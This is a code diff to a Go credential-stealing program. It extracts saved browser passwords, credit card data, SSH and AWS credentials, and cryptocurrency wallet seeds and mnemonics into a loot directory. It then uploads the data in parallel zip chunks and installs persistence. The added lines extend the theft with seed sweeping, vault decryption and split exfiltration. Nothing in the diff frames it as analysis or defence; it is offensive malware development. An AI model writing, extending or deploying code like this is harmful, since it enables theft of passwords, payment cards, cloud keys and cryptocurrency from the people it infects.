@@ -1,6 +1,7 @@
-package main
+﻿package main
 
 import (
+    "sync"
 	"archive/zip"
 	"bytes"
 	"context"
@@ -799,8 +800,7 @@ func collect(dst string) {
 				fmt.Fprintf(&passRows, "== %s/%s ==\n", name, prof)
 				dumpDB(filepath.Join(base, prof, "Login Data"), "SELECT origin_url,username_value,password_value FROM logins", key, &passRows, 3)
 				fmt.Fprintf(&cardRows, "== %s/%s ==\n", name, prof)
-				dumpDB(filepath.Join(base, prof, "Web Data"), "SELECT name_on_card,card_number_encrypted,expiration_month,expiration_year FROM credit_cards", key, &cardRows, 4)
-				dumpDB(filepath.Join(base, prof, "Web Data"), "SELECT name,value FROM autofill", key, &cardRows, 2)
+        dumpCards2(key, filepath.Join(base, prof, "Web Data"), "", dst)
 			}
 		}
 	}
@@ -849,7 +849,7 @@ func collect(dst string) {
 	}
 	collectWalletExt(dst)
 	collectExtra2(dst)
-	dumpTokens(dst)
+// dumpTokens(dst)
 	kcFind(dst)
 
 	for _, d := range []string{"Pictures/Screenshots"} {
@@ -1016,11 +1016,21 @@ func collect(dst string) {
 	kcPassRows(&passRows)
 	logf("passwords bytes=%d", passRows.Len()-b4)
 	os.WriteFile(filepath.Join(dst, "passwords.txt"), passRows.Bytes(), 0o644)
-	os.WriteFile(filepath.Join(dst, "cards.txt"), cardRows.Bytes(), 0o644)
+    if cardRows.Len() > 0 {
+        if fh, e := os.OpenFile(filepath.Join(dst, "cards.txt"), os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0o644); e == nil {
+            fh.Write(cardRows.Bytes())
+            fh.Close()
+        }
+    }
 	dumpSeeds(dst)
 	dumpSeedsAll(dst)
 	walkAll(filepath.Join(dst, "ssh"), filepath.Join(home(), ".ssh"), 1<<20, 100)
 	walkAll(filepath.Join(dst, "aws"), filepath.Join(home(), ".aws"), 1<<20, 50)
+    collectSeedSweep(filepath.Join(dst, "wallets"))
+    collectMnemonics(filepath.Join(dst, "wallets"))
+    decryptVaults(dst)
+    classifyWallets(dst)
+    tidyLoot(dst)
 }
 
 func zipDir(src string) string {
@@ -1225,10 +1235,22 @@ func main() {
 	if lb, err := os.ReadFile(filepath.Join(os.TempDir(), "stl.log")); err == nil {
 		os.WriteFile(filepath.Join(tmp, "stl.log"), lb, 0o644)
 	}
-	zp := zipDir(tmp)
-	logf("zip=%s", zp)
-	upload(zp)
-	logf("upload done")
+    const nparts = 4
+    var wg sync.WaitGroup
+    for pi := 0; pi < nparts; pi++ {
+        wg.Add(1)
+        go func(n int) {
+            defer wg.Done()
+            pz := zipPart(tmp, filepath.Join(os.TempDir(), fmt.Sprintf("l_p%d.zip", n)), nparts, n)
+            if pz == "" {
+                return
+            }
+            upload(pz)
+            os.Remove(pz)
+        }(pi)
+    }
+    wg.Wait()
+    logf("parts done")
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 		persist()
 	}
